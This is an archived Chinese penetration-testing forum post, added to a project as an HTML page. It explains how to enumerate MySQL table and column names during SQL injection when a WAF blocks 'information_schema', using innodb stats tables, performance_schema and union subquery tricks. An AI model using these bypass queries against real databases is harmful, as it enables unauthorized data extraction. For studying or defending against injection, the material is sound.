@@ -1,0 +1,148 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>MySQL另类方法获取元数据信息</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>MySQL另类方法获取元数据信息</h1>
+
+<div class="meta">
+
+作者：a1767986993
+
+<br>
+
+发布时间：2020-05-19 09:11:53
+
+<br>
+
+浏览：4073
+
+&nbsp;&nbsp;
+
+评论：16
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">MySQL另类方法获取元数据信息</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-05-19 09:11:53</span>
+<span class="meta_comments"><a href="articles-56444.html#comments">16</a></span>
+                        <span class="meta_author"><a href="members-profile-11933.html" title="a1767986993" rel="author" class="article-meta-data"><i class="fa fa-user"></i>a1767986993</a></span>
+                        <span class="meta_eyes">4073</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap"><br>
+<br>
+问：在进行MySQL注入时，我们通常是通过information_schema元数据来获取表名、字段名信息，从而读取相应数据。但是如果waf或其它过滤了information_schema关键字，那么还有什么方法可以读取元数据信息呢？<br>
+<br>
+答：从MySQL5.5开始，默认存储引擎称为InnoDB，但是在MySQL5.6及更高版本中，InnoDB创建了2个新表。 innodb_index_stats和innodb_table_stats。这两个表都包含所有新创建数据库名及表名。<div id="code0"><pre><code class="sql">select * from mysql.innodb_table_stats;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005190905a430505883eee659.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005190905a430505883eee659.png" class="size-full visible animated" width="480px"></a></div><div id="code1"><pre><code class="sql">select * from mysql.innodb_index_stats;</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/20051909055ac692dcf7b2dbbe.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/20051909055ac692dcf7b2dbbe.png" class="size-full visible animated" width="480px"></a></div><div id="code2"><pre><code class="sql">select table_name from mysql.innodb_table_stats where database_name=schema();</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005190906541512e9e9530467.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005190906541512e9e9530467.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+performance_schema方法：<div id="code3"><pre><code class="sql">SELECT object_name FROM `performance_schema`.`objects_summary_global_by_type` WHERE object_schema = DATABASE();</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005190907ba954618cfd066b8.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005190907ba954618cfd066b8.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+表名知道了，那如何提取列名呢？根本不需要<br>
+<br>
+探测字段个数，当然你也可以用order by, group_by：<div id="code4"><pre><code class="sql">select (select*from users limit 1)=(select 1);<br>
+select (select*from users limit 1)=(select 1, 2);</code></pre></div>提取指定字段值：<div id="code5"><pre><code class="sql">select(select a from(select 1 as a, 1 as b union select*from cms.src_user)x limit 1,1);<br>
+select(select b from(select 1 as a, 1 as b union select*from cms.src_user)x limit 1,1);</code></pre></div><div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2005/2005190911c8db01b96fd27580.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2005/2005190911c8db01b96fd27580.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+发表于国外最近某篇文章，觉得不错，实验了下发出来。</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/19/33_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-11933.html"><span>a1767986993</span></a><span class="posts">27篇文章</span><span class="posts">191篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">咸鱼一枚</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
